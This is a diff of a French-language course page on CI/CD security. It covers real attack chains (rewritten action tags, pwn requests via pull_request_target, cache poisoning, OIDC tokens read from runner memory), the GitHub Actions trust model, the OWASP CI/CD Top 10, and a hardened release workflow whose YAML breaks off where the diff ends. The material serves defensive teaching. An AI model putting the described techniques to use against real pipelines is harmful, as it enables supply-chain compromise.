@@ -338,11 +338,13 @@ body.drawer-open{overflow:hidden}
 </li>
 <li><a href="#module-4-securite-de-la-cicd-et-du-build">Module 4 — Sécurité de la CI/CD et du build</a>
 <ul class="toc-sub">
-<li><a href="#41-pourquoi-la-cicd-est-le-point-de-rupture">4.1 Pourquoi la CI/CD est le point de rupture</a></li>
-<li><a href="#42-les-dix-risques-cicd-owasp-top-10-cicd">4.2 Les dix risques CI/CD (OWASP Top 10 CI/CD)</a></li>
-<li><a href="#43-anatomie-dun-workflow-durci-github-actions">4.3 Anatomie d'un workflow durci (GitHub Actions)</a></li>
-<li><a href="#44-audit-express-dun-workflow-15-minutes">4.4 Audit express d'un workflow (15 minutes)</a></li>
-<li><a href="#45-tp-4-durcir-un-pipeline-compromettable">4.5 TP 4 — Durcir un pipeline compromettable</a></li>
+<li><a href="#41-pourquoi-la-cicd-est-devenue-la-cible-principale">4.1 Pourquoi la CI/CD est devenue la cible principale</a></li>
+<li><a href="#42-le-modele-dexecution-de-github-actions">4.2 Le modèle d'exécution de GitHub Actions</a></li>
+<li><a href="#43-owasp-top-10-cicd-grille-de-lecture">4.3 OWASP Top 10 CI/CD : grille de lecture</a></li>
+<li><a href="#44-anatomie-dun-workflow-durci">4.4 Anatomie d'un workflow durci</a></li>
+<li><a href="#45-audit-express-dun-workflow-15-minutes">4.5 Audit express d'un workflow (15 minutes)</a></li>
+<li><a href="#46-tp-4-durcir-un-pipeline-compromettable">4.6 TP 4 — Durcir un pipeline compromettable</a></li>
+<li><a href="#47-verifiez-votre-comprehension">4.7 Vérifiez votre compréhension</a></li>
 </ul>
 </li>
 <li><a href="#module-5-supply-chain-sbom-vex-provenance-et-signature">Module 5 — Supply chain : SBOM, VEX, provenance et signature</a>
@@ -2853,27 +2855,173 @@ jobs:
 <blockquote>
 <p><strong>Objectifs</strong></p>
 <ul>
-<li>Expliquer pourquoi la CI/CD est devenue la cible principale et décrire les chaînes d'attaque réalistes.</li>
-<li>Durcir un workflow GitHub Actions (et transposer à GitLab CI/Jenkins) : permissions, épinglage/verrouillage, expressions, pull requests, environnements, runners, cache.</li>
-<li>Séparer les fiducies entre PR non fiable, build et publication, et appliquer le modèle « construire une fois, promouvoir par digest ».</li>
-<li>Produire des attestations de provenance et signer les artefacts, puis vérifier ces preuves.</li>
-<li>Auditer un pipeline existant en moins de 30 minutes avec une checklist éprouvée.</li>
+<li>Expliquer le modèle d'exécution d'un pipeline (événements, contextes, jetons, caches, runners) et pourquoi c'est une zone de confiance à part entière.</li>
+<li>Décrire les chaînes d'attaque réelles : <em>pwn request</em>, empoisonnement de cache, injection d'expression, réécriture de tags, vol de jeton OIDC, publication via trusted publishing détourné.</li>
+<li>Durcir un workflow GitHub Actions et transposer les mêmes contrôles à GitLab CI et Jenkins.</li>
+<li>Séparer PR non fiable, build, publication et déploiement ; construire une fois et promouvoir par digest.</li>
+<li>Produire et <strong>vérifier</strong> signatures, attestations de provenance et SBOM, y compris face à une provenance valide d'un build compromis.</li>
+<li>Auditer un pipeline existant en moins de 30 minutes et écrire un workflow de release défendable.</li>
 </ul>
 </blockquote>
-<p><strong>Durée</strong> : 3 h · <strong>Prérequis</strong> : Modules 1-3 · <strong>TP associé</strong> : TP 4.</p>
-<h2 id="41-pourquoi-la-cicd-est-le-point-de-rupture">4.1 Pourquoi la CI/CD est le point de rupture</h2>
-<p>La CI/CD concentre tout ce qu'un attaquant recherche : du code exécuté automatiquement, des identités à privilèges (publication, registre, cloud, production), de la connectivité réseau, et souvent une segmentation faible entre « PR » et « release ». Compromettre un runner ou un jeton de publication permet de diffuser du code malveillant <strong>signé et approuvé</strong> à tous les consommateurs.</p>
-<p>Les incidents récents illustrent trois motifs :</p>
-<ul>
-<li><strong>Actions mutables</strong> : en mars 2025, <code>tj-actions/changed-files</code> voit ses tags réécrits vers un commit malveillant qui affiche les secrets des runners dans les logs ; des milliers de dépôts sont exposés. En mars 2026, TeamPCP réécrit 76 des 77 tags de <code>trivy-action</code> et tous ceux de <code>setup-trivy</code>, en plus des images Docker de l'éditeur.</li>
-<li><strong>PR privilégiée + cache</strong> : en mai 2026, un <code>pull_request_target</code> sur TanStack exécute du code de fork, empoisonne le cache du gestionnaire de paquets, puis le workflow de release restaure ce cache. Le binaire malveillant lit les jetons OIDC dans la mémoire du processus runner (<code>/proc/&lt;pid&gt;/mem</code>) et publie via le <em>trusted publishing</em> npm légitime.</li>
-<li><strong>Jeton de publication volé en cascade</strong> : les identifiants récoltés lors de la compromission de Trivy permettent de publier LiteLLM (PyPI), Telnyx, puis de compromettre des actions Checkmarx. Un seul jeton devient une compromission multi-écosystèmes.</li>
-</ul>
+<p><strong>Durée</strong> : 4 h · <strong>Prérequis</strong> : Modules 1-3 · <strong>TP associé</strong> : TP 4.</p>
+<h2 id="41-pourquoi-la-cicd-est-devenue-la-cible-principale">4.1 Pourquoi la CI/CD est devenue la cible principale</h2>
+<p>La CI/CD concentre tout ce qu'un attaquant recherche : du code exécuté automatiquement, des identités à privilèges (publication de paquets, poussée d'images, rôles cloud, déploiement en production), de la connectivité réseau, et souvent une segmentation faible entre « PR » et « release ». Compromettre un runner ou un jeton de publication permet de diffuser du code malveillant <strong>signé et approuvé</strong> à tous les consommateurs : c'est le point de levier maximal.</p>
+<p>Trois incidents récents montrent trois motifs complémentaires.</p>
+<h3 id="mars-2025-tj-actions-les-tags-sont-mutables">Mars 2025 — tj-actions : les tags sont mutables</h3>
+<p><code>tj-actions/changed-files</code>, action très populaire, voit ses tags réécrits vers un commit malveillant. Le code détourne les commandes exécutées dans les workflows consommateurs pour afficher des secrets dans les logs du runner. Des milliers de dépôts sont exposés. Leçon : <strong>un tag Git n'est pas une identité immuable</strong>. <code>@v4</code> peut pointer aujourd'hui sur un code sain et demain sur autre chose.</p>
+<h3 id="mars-2026-teampcp-la-chaine-doutils-devient-le-vecteur">Mars 2026 — TeamPCP : la chaîne d'outils devient le vecteur</h3>
+<p>TeamPCP réécrit <strong>76 des 77 tags</strong> de <code>trivy-action</code> et tous ceux de <code>setup-trivy</code>, en plus des images Docker Hub de l'éditeur, après compromission de la chaîne de publication. Les identifiants récoltés permettent de publier LiteLLM 1.82.7 et 1.82.8, Telnyx SDK, puis de compromettre des actions Checkmarx (KICS). L'incident est suivi sous <strong>CVE-2026-33634, CVSS 9,4</strong>. Un seul jeton ou accès éditeur devient une compromission multi-écosystèmes : npm, PyPI, images, actions.</p>
+<h3 id="mai-2026-mini-shai-hulud-le-workflow-de-confiance-execute-lattaquant">Mai 2026 — Mini Shai-Hulud : le workflow de confiance exécute l'attaquant</h3>
+<p>Sur TanStack, un <code>pull_request_target</code> exécute du code de fork. Le code empoisonne le cache du gestionnaire de paquets ; le workflow de release restaure ce cache. Le binaire malveillant lit les jetons OIDC dans la mémoire du processus runner (<code>/proc/&lt;pid&gt;/mem</code>) — le jeton est éphémère, mais valide pendant la fenêtre d'exploitation — puis publie via le <strong>trusted publishing npm légitime</strong> du projet. Bilan : <strong>84 versions malveillantes sur 42 paquets TanStack</strong> (CVE-2026-45321). La vague touche ensuite UiPath, Mistral, guardrails-ai, puis AntV (<strong>639 versions, 323 paquets</strong>). Le 14 juillet 2026, un nouvel incident AsyncAPI montre une variante : <strong>provenance valide</strong> mais charge utile stockée sur IPFS et téléchargée à l'exécution. Le 21 octobre 2026, LiteLLM 1.107.0 illustre encore la réutilisation d'un canal de publication officiel.</p>
 <blockquote>
 <p><strong>Risque 2026 — leçon centrale</strong>
 Une <strong>provenance valide</strong> prouve qu'un artefact a été construit par un workflow donné, pas que ce workflow était sain. Si du code non fiable s'exécute dans le workflow de confiance, ou si son cache est empoisonné, l'artefact porte une attestation parfaitement valide tout en étant malveillant. La confiance doit porter sur <strong>toute la chaîne d'exécution</strong> : code de workflow, actions, cache, runner, dépendances, et identités.</p>
 </blockquote>
-<h2 id="42-les-dix-risques-cicd-owasp-top-10-cicd">4.2 Les dix risques CI/CD (OWASP Top 10 CI/CD)</h2>
+<h2 id="42-le-modele-dexecution-de-github-actions">4.2 Le modèle d'exécution de GitHub Actions</h2>
+<p>Comprendre ce modèle est indispensable pour raisonner sur les privilèges. Un workflow comporte des <strong>événements</strong> déclencheurs, des <strong>jobs</strong> (chacun sur un runner), des <strong>steps</strong> (actions ou commandes shell), un <strong>contexte</strong> d'expressions <code>${{ }}</code> et un <strong>jeton</strong> <code>GITHUB_TOKEN</code> généré pour l'exécution.</p>
+<h3 id="evenements-et-contexte-de-confiance">Événements et contexte de confiance</h3>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Déclencheur</th>
+<th>Contexte</th>
+<th>Code exécuté</th>
+<th><code>GITHUB_TOKEN</code></th>
+<th>Secrets</th>
+<th>Point d'attention</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>pull_request</code> (fork)</td>
+<td>Branche de base pour le workflow, PR en lecture</td>
+<td>Code de la PR</td>
+<td>Lecture seule, pas de secrets</td>
+<td>Non</td>
+<td>Sûr pour compiler et tester, sans publication</td>
+</tr>
+<tr>
+<td><code>pull_request</code> (branche interne)</td>
+<td>Dépôt, secrets disponibles selon réglages</td>
+<td>Code de la PR</td>
+<td>Peut être en écriture selon la config</td>
+<td>Oui</td>
+<td>Protégez les branches et limitez les permissions</td>
+</tr>
+<tr>
+<td><code>pull_request_target</code></td>
+<td><strong>Branche de base</strong>, contexte du dépôt de base</td>
+<td>Le workflow de base ; si vous faites <code>checkout</code> du head de PR, vous exécutez du code non fiable</td>
+<td><strong>Écriture</strong> (selon config)</td>
+<td><strong>Oui</strong></td>
+<td>Ne jamais faire <code>checkout</code> de la PR puis exécuter du code</td>
+</tr>
+<tr>
+<td><code>workflow_run</code></td>
+<td>Branche par défaut</td>
+<td>Le workflow de la branche par défaut ; il peut télécharger des artefacts de l'exécution précédente</td>
+<td>Écriture possible</td>
+<td>Oui</td>
+<td>Traitez les artefacts et sorties comme non fiables</td>
+</tr>
+<tr>
+<td><code>push</code> de tag, <code>workflow_dispatch</code>, <code>schedule</code></td>
+<td>Référence poussée</td>
+<td>Code du dépôt</td>
+<td>Selon permissions</td>
+<td>Oui</td>
+<td>Excellent déclencheur de release s'il est protégé</td>
+</tr>
+<tr>
+<td><code>issue_comment</code>, <code>pull_request_review_comment</code></td>
+<td>Dépôt de base</td>
+<td>Le workflow de base (souvent par un mainteneur)</td>
+<td>Écriture possible</td>
+<td>Oui</td>
+<td>Ne jamais exécuter une commande contenue dans le commentaire</td>
+</tr>
+</tbody>
+</table></div>
+<p>Le couple <code>pull_request_target</code> + <code>checkout</code> du head de la PR est la racine du <strong>pwn request</strong>. Le workflow s'exécute dans le dépôt de base avec les secrets et le jeton d'écriture, mais exécute les scripts de la PR (scripts de build, <code>postinstall</code>, <code>Makefile</code>, code de test). Même sans <code>checkout</code>, un <code>npm install</code> ou un <code>pip install</code> dans un <code>pull_request_target</code> peut exécuter du code de la PR si des fichiers sont récupérés.</p>
+<h3 id="identites-github_token-et-oidc">Identités : <code>GITHUB_TOKEN</code> et OIDC</h3>
+<p>Le <code>GITHUB_TOKEN</code> est un jeton éphémère limité au dépôt, dont les permissions sont calculées à partir des réglages du dépôt/organisation puis restreintes par le bloc <code>permissions</code> du workflow et du job. Par défaut, le comportement varie : ne vous y fiez pas, écrivez <code>permissions: {}</code> au niveau du workflow et n'accordez que le nécessaire au job.</p>
+<p>Pour accéder à un cloud ou à un registre sans clé longue durée, le runner demande un <strong>jeton OIDC</strong> au fournisseur. Le jeton est un JWT signé, avec une audience, une durée courte, et des <em>claims</em> :</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Claim</th>
+<th>Exemple</th>
+<th>Usage dans une politique de confiance</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>iss</code></td>
+<td><code>https://token.actions.githubusercontent.com</code></td>
+<td>Vérifier l'émetteur</td>
+</tr>
+<tr>
+<td><code>aud</code></td>
+<td><code>sts.amazonaws.com</code></td>
+<td>Vérifier le destinataire</td>
+</tr>
+<tr>
+<td><code>sub</code></td>
+<td><code>repo:acme@123456/app@456789:environment:production</code></td>
+<td>Restreindre dépôt, propriétaire et environnement</td>
+</tr>
+<tr>
+<td><code>repository</code></td>
+<td><code>acme/app</code></td>
+<td>Vérifier le nom logique</td>
+</tr>
+<tr>
+<td><code>repository_id</code></td>
+<td><code>456789</code></td>
+<td>Vérifier l'identité numérique (non renommable)</td>
+</tr>
+<tr>
+<td><code>ref</code></td>
+<td><code>refs/tags/v1.4.2</code></td>
+<td>Restreindre branches/tags</td>
+</tr>
+<tr>
+<td><code>environment</code></td>
+<td><code>production</code></td>
+<td>Imposer un environnement protégé</td>
+</tr>
+<tr>
+<td><code>job_workflow_ref</code></td>
+<td><code>acme/.github/.github/workflows/release.yml@refs/tags/v1</code></td>
+<td><strong>Limiter aux workflows centraux</strong></td>
+</tr>
+<tr>
+<td><code>workflow_ref</code></td>
+<td><code>acme/app/.github/workflows/release.yml@refs/tags/v1</code></td>
+<td>Restreindre au workflow appelé</td>
+</tr>
+</tbody>
+</table></div>
+<p>Depuis le <strong>15 juillet 2026</strong>, pour les dépôts créés après cette date, GitHub a rendu les claims <code>sub</code> <strong>immuables</strong> en incluant les identifiants numériques du propriétaire et du dépôt : <code>repo:acme@123456/app@456789:environment:production</code>. Un renommage ou un transfert de dépôt ne permet donc plus de réutiliser une politique de confiance existante. Les dépôts antérieurs conservent l'ancien format tant qu'ils ne sont pas migrés : <strong>vérifiez le format accepté par chaque politique</strong> et préférez <code>sub</code> avec identifiants ou conditions sur <code>job_workflow_ref</code> + <code>repository_id</code>.</p>
+<blockquote>
+<p><strong>Piège</strong>
+Une politique OIDC qui accepte <code>repo:acme/*</code> et <code>aud</code> sans condition d'environnement permet à <strong>n'importe quel dépôt et n'importe quelle branche</strong> d'acme d'assumer le rôle de production. Écrivez la politique la plus étroite possible : dépôt exact, environnement, et idéalement <code>job_workflow_ref</code> pour n'autoriser que le workflow central de release.</p>
+</blockquote>
+<h3 id="cache-artefacts-et-runners">Cache, artefacts et runners</h3>
+<ul>
+<li><strong>Cache</strong> : le cache n'est pas une donnée de confiance. Il peut contenir des modules compilés, des binaires, des fichiers de configuration. Un cache écrit par un workflow non fiable et restauré par un workflow de confiance est un vecteur d'exécution (Mini Shai-Hulud). Isolez les clés et les périmètres, désactivez le cache dans les contextes non fiables, ou n'utilisez que des caches reconstruits à partir de sources vérifiées.</li>
+<li><strong>Artefacts</strong> : un artefact téléchargé par un workflow privilégié (via <code>workflow_run</code> ou <code>download-artifact</code>) doit être considéré comme non fiable. Vérifiez son origine, préférez une reconstruction depuis une source vérifiée, ou signez/attestez l'artefact dans une frontière de confiance claire.</li>
+<li><strong>Runners</strong> : les runners hébergés sont éphémères. Les runners auto-hébergés sont pratiques mais deviennent des serveurs persistants avec les secrets des jobs, l'accès au réseau interne et éventuellement le socket Docker. Un runner partagé entre PR et release est un point de compromission de production.</li>
+</ul>
+<h3 id="actions-tags-et-verrouillage">Actions, tags et verrouillage</h3>
+<p>Une action tierce est du code exécuté dans votre job. Les protections de 2026 :</p>
+<ul>
+<li><strong>Épinglage par SHA complet</strong> : <code>uses: owner/action@&lt;sha de 40 caractères&gt; # vX.Y.Z</code>. Le SHA ne peut pas être déplacé. Mettez à jour via un outil (Dependabot, Renovate, mise à jour automatisée) et revoyez le diff.</li>
+<li><strong><code>actions.lock</code> et politique « Require lockfile »</strong> : GitHub propose un fichier de verrouillage des dépendances d'actions, généré et mis à jour par outillage, que l'organisation peut exiger. Il couvre les actions et leurs dépendances transitives, vérifie l'identité du dépôt source à l'exécution et protège contre les tags réécrits et les <em>impostor commits</em>. Il <strong>ne remplace pas</strong> l'épinglage SHA des <strong>reusable workflows</strong> (<code>jobs.&lt;id&gt;.uses</code>), qui doit rester sur SHA.</li>
+<li><strong>Releases immuables</strong> : activer l'immuabilité des releases empêche de remplacer les assets d'une release publiée. Cela ne remplace pas la vérification de signature, mais réduit la fenêtre de substitution après publication.</li>
+<li><strong>Allowlist d'actions</strong> au niveau de l'organisation : autoriser les éditeurs nécessaires, bloquer les actions inconnues, et revoir les intégrations tierces.</li>
+</ul>
+<h2 id="43-owasp-top-10-cicd-grille-de-lecture">4.3 OWASP Top 10 CI/CD : grille de lecture</h2>
 <div class="table-wrap"><table>
 <thead>
 <tr>
@@ -2887,82 +3035,82 @@ Une <strong>provenance valide</strong> prouve qu'un artefact a été construit p
 <tr>
 <td>CICD-SEC-1</td>
 <td>Contrôle de flux insuffisant</td>
-<td>Un contributeur peut modifier un workflow et déclencher une release</td>
-<td>Protection des fichiers de workflow, règles de branche, environnements approuvés</td>
+<td>Un contributeur modifie un workflow et déclenche une release</td>
+<td>Règles de branche, code owners sur <code>.github/</code>, environnements approuvés</td>
 </tr>
 <tr>
 <td>CICD-SEC-2</td>
-<td>Gestion des identités et accès inadéquate</td>
+<td>Gestion des identités inadéquate</td>
 <td>Jeton d'organisation trop large, PAT longue durée, compte partagé</td>
-<td>Permissions par job, OIDC, fine-grained tokens, revue des identités</td>
+<td>Permissions par job, OIDC, jetons fine-grained, revue des identités</td>
 </tr>
 <tr>
 <td>CICD-SEC-3</td>
 <td>Abus de la chaîne de dépendances</td>
-<td>Action tierce compromise, typosquatting, script <code>postinstall</code></td>
-<td>Pins SHA/lockfiles, lockfiles de paquets, scripts désactivés, curation, cooldown</td>
+<td>Action compromise, typosquatting, script <code>postinstall</code></td>
+<td>Pins SHA/lockfile, scripts désactivés, curation, cooldown</td>
 </tr>
 <tr>
 <td>CICD-SEC-4</td>
 <td>Empoisonnement du pipeline (PPE)</td>
-<td>Modification d'un script/CI appelé par un workflow privilégié ; <code>pull_request_target</code></td>
-<td>Séparer workflow de PR et de release, ne jamais exécuter du code de fork avec des secrets</td>
+<td><code>pull_request_target</code> exécute du code de PR ; modification d'un script appelé par la release</td>
+<td>Séparer PR et release ; aucun code de fork avec secrets ou écriture</td>
 </tr>
 <tr>
 <td>CICD-SEC-5</td>
 <td>Contrôle d'accès basé sur le pipeline insuffisant</td>
-<td>Le job de build peut publier, signer, déployer en prod</td>
-<td>Permissions minimales par job, séparation build/publication/déploiement</td>
+<td>Le job de build peut publier, signer et déployer en prod</td>
+<td>Permissions minimales, séparation build/publication/déploiement</td>
 </tr>
 <tr>
 <td>CICD-SEC-6</td>
-<td>Hygiène des identifiants insuffisante</td>
-<td>Secrets dans les logs, secret partagé entre repos, pas de rotation</td>
+<td>Hygiène des identifiants</td>
+<td>Secrets dans les logs, secret partagé entre dépôts, rotation absente</td>
 <td>Masquage, environnements, OIDC, coffre, durée de vie courte</td>
 </tr>
 <tr>
 <td>CICD-SEC-7</td>
 <td>Configuration système non sûre</td>
-<td>Runner self-hosted exposé, Docker socket, cache partagé</td>
-<td>Runners éphémères isolés, réseau restreint, pas de socket Docker sur le runner de build</td>
+<td>Runner auto-hébergé exposé, socket Docker, cache partagé</td>
+<td>Runners éphémères isolés, réseau restreint, pas de socket hôte</td>
 </tr>
 <tr>
 <td>CICD-SEC-8</td>
-<td>Usage non gouverné de services tiers</td>
-<td>Action inconnue, webhook vers un SaaS, intégration OAuth non revue</td>
-<td>Allowlist d'actions, revue des intégrations, politique d'organisation</td>
+<td>Services tiers non gouvernés</td>
+<td>Action inconnue, webhook vers un SaaS, OAuth non revu</td>
+<td>Allowlist, revue des intégrations, politique d'organisation</td>
 </tr>
 <tr>
 <td>CICD-SEC-9</td>
 <td>Intégrité des artefacts non vérifiée</td>
-<td>Tag d'image réécrit, artefact non signé promu en production</td>
-<td>Digests, signatures, attestations, vérification à l'admission et au déploiement</td>
+<td>Tag d'image réécrit, artefact non signé promu en prod</td>
+<td>Digests, signatures, attestations, admission et vérification au déploiement</td>
 </tr>
 <tr>
 <td>CICD-SEC-10</td>
-<td>Journalisation et visibilité insuffisantes</td>
+<td>Journalisation et visibilité</td>
 <td>Aucune alerte sur changement de workflow ou d'identité</td>
-<td>Journal d'audit, SIEM, alertes sur événements critiques, conservation</td>
+<td>Journal d'audit, SIEM, alertes, conservation</td>
 </tr>
 </tbody>
 </table></div>
-<h2 id="43-anatomie-dun-workflow-durci-github-actions">4.3 Anatomie d'un workflow durci (GitHub Actions)</h2>
-<p>Voici les règles à appliquer par défaut, puis un exemple complet.</p>
+<h2 id="44-anatomie-dun-workflow-durci">4.4 Anatomie d'un workflow durci</h2>
+<h3 id="les-regles-par-defaut">Les règles par défaut</h3>
 <ol>
-<li><strong>Permissions vides au niveau du workflow</strong> (<code>permissions: {}</code>), puis accord explicite au niveau du job. Par défaut, <code>GITHUB_TOKEN</code> peut souvent être en lecture seule ou en écriture selon les réglages du dépôt/organisation : ne dépendez pas de ce réglage, imposez-le.</li>
-<li><strong>Actions épinglées</strong> à un commit SHA complet vérifié (<code>owner/action@&lt;sha&gt; # vX.Y.Z</code>) ou couvertes par un <strong>fichier de verrouillage</strong> (<code>actions.lock</code>) mis à jour par un outil et revu en PR. Les tags sont mutables, y compris chez un éditeur réputé.</li>
-<li><strong>Lockfile de dépendances des actions</strong> quand votre plateforme le propose : il inclut les dépendances transitives, vérifie l'identité du dépôt source à l'exécution et résiste aux <em>impostor commits</em>. Il ne remplace pas l'épinglage SHA des <strong>reusable workflows</strong> (<code>jobs.&lt;id&gt;.uses</code>), qui doivent rester sur SHA.</li>
-<li><strong>Déclencheurs maîtrisés</strong> : un workflow qui détient des secrets ou un rôle cloud ne se déclenche que sur <code>push</code> de tag, <code>workflow_dispatch</code>, ou un événement de confiance, idéalement protégé par un <strong>environment</strong> avec relecteurs obligatoires et restriction de branches/tags.</li>
-<li><strong>Aucune exécution de code de fork avec des privilèges</strong> : <code>pull_request_target</code> ne doit pas faire <code>checkout</code> du head de la PR ; si un commentaire de prévisualisation est nécessaire, utilisez un workflow non privilégié + <code>workflow_run</code> isolé, ou une architecture <em>two-workflows</em> sans partage de secrets ni de cache.</li>
-<li><strong>Cache isolé</strong> : un job qui exécute du code non fiable n'écrit pas dans un cache restauré par un job de publication. Désactivez le cache sur les contextes non fiables, ou séparez les clés et les périmètres.</li>
-<li><strong>Entrées non fiables traitées comme des données</strong> : jamais d'expression <code>${{ github.event.* }}</code> directement dans <code>run:</code>. Passez par <code>env:</code> et citez les variables (<code>"$TITRE"</code>), ou utilisez <code>actions/github-script</code> avec des arguments.</li>
-<li><strong>Pas de jeton persistant dans le checkout</strong> (<code>persist-credentials: false</code>) sauf besoin explicite ; nettoyez les identifiants à la fin si nécessaire.</li>
-<li><strong>Environnements de publication protégés</strong> : approbation humaine, branches/tags autorisés, secrets d'environnement dédiés, OIDC avec <code>sub</code> incluant l'environnement.</li>
-<li><strong>Sorties et permissions séparées</strong> : le job qui construit n'a pas forcément le droit de signer ni de déployer ; un job qui signe n'exécute pas de code de build non fiable.</li>
-<li><strong>Artefacts par digest, signés et attestés</strong> ; SBOM généré et attaché ; le déploiement vérifie signature, provenance et identité du signataire.</li>
-<li><strong>Runners</strong> : hébergés ou éphémères auto-hébergés isolés, pas de secrets longue durée sur la machine, réseau en sortie restreint, pas d'accès au socket Docker de l'hôte, mise à jour automatique, journalisation des accès.</li>
+<li><strong><code>permissions: {}</code></strong> au niveau du workflow, permissions explicites au niveau du job.</li>
+<li><strong>Actions épinglées par SHA complet</strong> ou couvertes par <code>actions.lock</code> ; reusable workflows épinglés par SHA.</li>
+<li><strong>Déclencheurs maîtrisés</strong> : le workflow qui détient des secrets ou un rôle cloud se déclenche sur <code>push</code> de tag, <code>workflow_dispatch</code>, ou un événement de confiance, protégé par un <strong>environment</strong> avec relecteurs obligatoires et restriction de tags/branches.</li>
+<li><strong>Aucun code de fork avec privilèges</strong> : pas de <code>checkout</code> du head de PR dans <code>pull_request_target</code>, pas de <code>workflow_run</code> qui exécute des artefacts non vérifiés.</li>
+<li><strong>Cache isolé</strong> : les jobs non fiables n'écrivent pas dans un cache restauré par les jobs de publication.</li>
+<li><strong>Entrées non fiables traitées comme des données</strong> : jamais de <code>${{ github.event.* }}</code> dans <code>run:</code> ; passez par <code>env:</code> et citez les variables.</li>
+<li><strong><code>persist-credentials: false</code></strong> au checkout sauf besoin explicite, pour ne pas laisser le jeton dans <code>.git/config</code>.</li>
+<li><strong>Environnements protégés</strong> pour la publication : approbation humaine, tags autorisés, secrets d'environnement dédiés, OIDC avec <code>sub</code> incluant l'environnement.</li>
+<li><strong>Séparation des responsabilités</strong> : le build ne signe pas et ne déploie pas ; la signature n'exécute pas de code de build non fiable.</li>
+<li><strong>Artefacts par digest</strong>, signés et attestés, SBOM attaché ; le déploiement vérifie signature, provenance et identité du signataire.</li>
+<li><strong>Runners</strong> : hébergés ou auto-hébergés éphémères et isolés, pas de secrets longue durée, réseau de sortie restreint, pas de socket Docker de l'hôte.</li>
+<li><strong>Journalisation et alertes</strong> sur les événements critiques (modification de workflow, de règles de branche, d'environnement, de collaborateurs, échecs OIDC).</li>
 </ol>
-<h3 id="exemple-de-workflow-de-release-durci">Exemple de workflow de release durci</h3>
+<h3 id="exemple-complet-release-protegee-avec-oidc">Exemple complet : release protégée avec OIDC</h3>
 <pre><code class="language-yaml">name: release
 
 on:
@@ -2978,64 +3126,99 @@ concurrency:
 
 env:
   IMAGE: ghcr.io/acme/app
+  AWS_REGION: eu-west-1
+  AWS_ROLE: arn:aws:iam::123456789012:role/gha-app-release
 
 jobs:
-  build-scan-publish:
-    runs-on: ubuntu-latest
-    environment: release              # relecteurs obligatoires + tags v* autorisés
+  build:
+    runs-on: ubuntu-24.04
     permissions:
-      contents: read
-      packages: write                 # nécessaire pour pousser l'image
-      id-token: write                 # nécessaire aux attestations / keyless
-      attestations: write
+      contents: read                 # lire le dépôt uniquement
+    outputs:
+      digest: ${{ steps.build.outputs.digest }}
     steps:
-      - name: Checkout
-        uses: actions/checkout@&lt;sha-epingle&gt;      # vX.Y.Z, commit complet vérifié
+      - uses: actions/checkout@&lt;sha-epingle&gt;   # vX.Y.Z
         with:
           persist-credentials: false
 
-      - name: Set up Buildx
-        uses: docker/setup-buildx-action@&lt;sha-epingle&gt;
-
-      - name: Login GHCR
-        uses: docker/login-action@&lt;sha-epingle&gt;
-        with:
-          registry: ghcr.io
-          username: ${{ github.actor }}
-          password: ${{ secrets.GITHUB_TOKEN }}
-
-      - name: Build et push (provenance + SBOM BuildKit)
+      - name: Build image (sans push)
         id: build
         uses: docker/build-push-action@&lt;sha-epingle&gt;
         with:
           context: .
-          push: true
-          tags: ${{ env.IMAGE }}:${{ github.ref_name }}
-          provenance: mode=max
-          sbom: true
+          load: true
+          push: false
+          tags: ${{ env.IMAGE }}:candidate
 
-      - name: Générer le SBOM CycloneDX
-        uses: anchore/sbom-action@&lt;sha-epingle&gt;
-        with:
-          image: ${{ env.IMAGE }}@${{ steps.build.outputs.digest }}
-          format: cyclonedx-json
-          output-file: sbom.cdx.json
-
-      - name: Scanner l'image (échec sur vulnérabilités exploitables)
+      - name: Scan avant publication
         uses: aquasecurity/trivy-action@&lt;sha-epingle&gt;
         with:
-          image-ref: ${{ env.IMAGE }}@${{ steps.build.outputs.digest }}
+          image-ref: ${{ env.IMAGE }}:candidate
           severity: &quot;HIGH,CRITICAL&quot;
           ignore-unfixed: true
           exit-code: &quot;1&quot;
           format: sarif
           output: trivy.sarif
 
+      - name: Sauvegarder l'image et le SBOM en artefacts
+        run: |
+          set -euo pipefail
+          docker save &quot;${IMAGE}:candidate&quot; -o image.tar
+        env:
+          IMAGE: ${{ env.IMAGE }}
+
+      - uses: actions/upload-artifact@&lt;sha-epingle&gt;
+        with:
+          name: image-candidate
+          path: image.tar
+          retention-days: 1
+
+  publish:
+    needs: build
+    runs-on: ubuntu-24.04
+    environment: release               # relecteurs obligatoires + tags v* autorisés
+    permissions:
+      contents: read
+      packages: write                  # pousser l'image
+      id-token: write                  # OIDC + signature/attestation keyless
+      attestations: write
+    steps:
+      - uses: actions/checkout@&lt;sha-epingle&gt;
+        with:
+          persist-credentials: false
+
+      - uses: actions/download-artifact@&lt;sha-epingle&gt;
+        with:
+          name: image-candidate
+
+      - name: Charger l'image
+        run: |
+          set -euo pipefail
+          docker load -i image.tar
+
+      - name: Se connecter au registre
+        uses: docker/login-action@&lt;sha-epingle&gt;
+        with:
+          registry: ghcr.io
+          username: ${{ github.actor }}
+          password: ${{ secrets.GITHUB_TOKEN }}
+
+      - name: Pousser l'image et récupérer le digest
+        id: push
+        run: |
+          set -euo pipefail
+          docker tag &quot;${IMAGE}:candidate&quot; &quot;${IMAGE}:${GITHUB_REF_NAME}&quot;
+          digest=&quot;$(docker push &quot;${IMAGE}:${GITHUB_REF_NAME}&quot; | awk '/digest:/ {print $3}')&quot;
+          echo &quot;digest=${digest}&quot; &gt;&gt; &quot;$GITHUB_OUTPUT&quot;
+          echo &quot;Image poussée : ${IMAGE}@${digest}&quot;
+        env:
+          IMAGE: ${{ env.IMAGE }}
+
       - name: Attestation de provenance GitHub
-        uses: actions/attest@&lt;sha-epingle&gt;          # ex. actions/attest@v4
+        uses: actions/attest@&lt;sha-epingle&gt;
         with:
           subject-name: ${{ env.IMAGE }}
-          subject-digest: ${{ steps.build.outputs.digest }}
+          subject-digest: ${{ steps.push.outputs.digest }}
           push-to-registry: true
 
       - name: Installer cosign
@@ -3047,23 +3230,36 @@ jobs:
           cosign sign --yes &quot;${IMAGE}@${DIGEST}&quot;
         env:
           IMAGE: ${{ env.IMAGE }}
-          DIGEST: ${{ steps.build.outputs.digest }}
+          DIGEST: ${{ steps.push.outputs.digest }}
 
-      - name: Attester le SBOM
+      - name: Récupérer l'identité AWS par OIDC (zéro clé statique)
+        uses: aws-actions/configure-aws-credentials@&lt;sha-epingle&gt;
+        with:
+          role-to-assume: ${{ env.AWS_ROLE }}
